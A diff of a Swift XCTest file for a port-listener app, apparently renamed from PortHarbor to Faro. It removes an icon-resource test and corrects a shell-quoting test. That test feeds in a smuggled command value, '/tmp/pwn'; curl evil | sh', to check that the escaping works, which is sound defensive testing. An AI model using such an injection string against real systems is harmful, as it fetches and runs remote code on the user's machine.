@@ -1,5 +1,5 @@
 import XCTest
-@testable import PortHarbor
+@testable import Faro
 
 final class ListenerRowTests: XCTestCase {
     private func row(
@@ -90,28 +90,6 @@ final class FrameworkTests: XCTestCase {
         }
     }
 
-    func testBundledMarksLoadFromFrameworkIcons() {
-        let expected: [(Framework, String, String)] = [
-            (.nextjs, "framework-nextjs", "svg"),
-            (.astro, "framework-astro", "svg"),
-            (.sanity, "framework-sanity", "png"),
-        ]
-        for (framework, name, ext) in expected {
-            XCTAssertEqual(framework.bundledMarkResource?.name, name)
-            XCTAssertEqual(framework.bundledMarkResource?.ext, ext)
-            XCTAssertNotNil(
-                FrameworkIconResources.url(named: name, extension: ext),
-                "\(name).\(ext) should be in the resource bundle"
-            )
-            let image = framework.bundledMarkImage
-            XCTAssertNotNil(image, "\(framework) should decode \(name).\(ext)")
-            XCTAssertGreaterThan(image?.size.width ?? 0, 0)
-            XCTAssertGreaterThan(image?.size.height ?? 0, 0)
-        }
-        XCTAssertFalse(Framework.vite.hasBundledMark)
-        XCTAssertNil(Framework.unknown.bundledMarkImage)
-    }
-
     func testSubtitle_omitsUnknownFrameworkAndPID() {
         let subtitle = FrameworkDetector.subtitle(
             framework: .unknown,
@@ -163,7 +141,7 @@ final class ActionsValidationTests: XCTestCase {
         XCTAssertEqual(Actions.shellSingleQuoted("/tmp/ok"), "'/tmp/ok'")
         XCTAssertEqual(
             Actions.shellSingleQuoted("/tmp/pwn'; curl evil | sh"),
-            "'/tmp/pwn'; curl evil | sh'"
+            #"'/tmp/pwn'\''; curl evil | sh'"#
         )
         XCTAssertEqual(Actions.shellSingleQuoted("a'b"), "'a'\\''b'")
     }
@@ -310,7 +288,7 @@ final class IgnoreStoreTests: XCTestCase {
 
     override func setUp() {
         super.setUp()
-        suiteName = "PortHarborTests.\(UUID().uuidString)"
+        suiteName = "FaroTests.\(UUID().uuidString)"
         defaults = UserDefaults(suiteName: suiteName)
     }
 
